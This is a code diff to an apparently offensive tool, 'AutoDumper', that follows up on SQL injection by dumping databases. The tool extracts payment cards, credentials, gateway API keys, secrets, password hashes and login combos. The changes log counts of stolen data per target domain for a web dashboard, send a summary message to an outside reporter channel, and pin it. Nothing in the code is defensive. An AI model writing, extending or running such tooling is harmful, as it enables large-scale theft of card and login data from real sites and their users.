@@ -572,7 +572,7 @@ class AutoDumper:
         self.key_validator = key_validator
         self.secret_extractor = secret_extractor
         
-        self.dump_dir = Path(getattr(config, 'dump_dir', 'dumps'))
+        self.dump_dir = Path(getattr(config, 'dumper_output_dir', getattr(config, 'dump_dir', 'dumps')))
         self.dump_dir.mkdir(parents=True, exist_ok=True)
         
         # Track dumped URLs to avoid re-dumping within the same session
@@ -914,6 +914,33 @@ class AutoDumper:
         
         # ── Step 8: Persist to DB ──
         self._persist(parsed, url)
+        
+        # ── Step 8b: Save dump metadata for webapp ──
+        try:
+            from urllib.parse import urlparse as _urlparse_meta
+            _domain_meta = _urlparse_meta(url).netloc.lower().split(":")[0]
+            # Build files dict with just basenames for the webapp
+            _files_meta = {}
+            for ftype, fpath in (parsed.files or {}).items():
+                if os.path.exists(fpath):
+                    _files_meta[ftype] = os.path.basename(fpath)
+            self.db.save_dump_meta(
+                url=url,
+                domain=_domain_meta,
+                source=parsed.source or 'unknown',
+                total_rows=parsed.total_rows or 0,
+                tables_dumped=list(parsed.tables_dumped) if parsed.tables_dumped else [],
+                num_cards=len(parsed.cards),
+                num_creds=len(parsed.credentials),
+                num_keys=len(parsed.gateway_keys),
+                num_secrets=len(parsed.secrets),
+                num_hashes=len(parsed.hashes),
+                num_emails=len(parsed.emails),
+                num_combos=len(parsed.combos_user_pass) + len(parsed.combos_email_pass),
+                files=_files_meta,
+            )
+        except Exception as e:
+            logger.debug(f"[AutoDump] Dump meta save error: {e}")
         
         # ── Step 9: Deeper table pass ──
         if dump_data.tables and sqli_result.injection_type == "union":
@@ -2087,7 +2114,11 @@ class AutoDumper:
                         f"{len(parsed.combos_email_pass)} email:pass")
         
         msg = "\n".join(lines)
-        await self.reporter._send_long_message(msg)
+        summary_msg = await self.reporter._send_long_message(msg)
+        
+        # ── Pin the summary message so it doesn't get lost ──
+        if summary_msg:
+            await self.reporter.pin_message(summary_msg)
         
         # ── Send card data ──
         if parsed.cards:
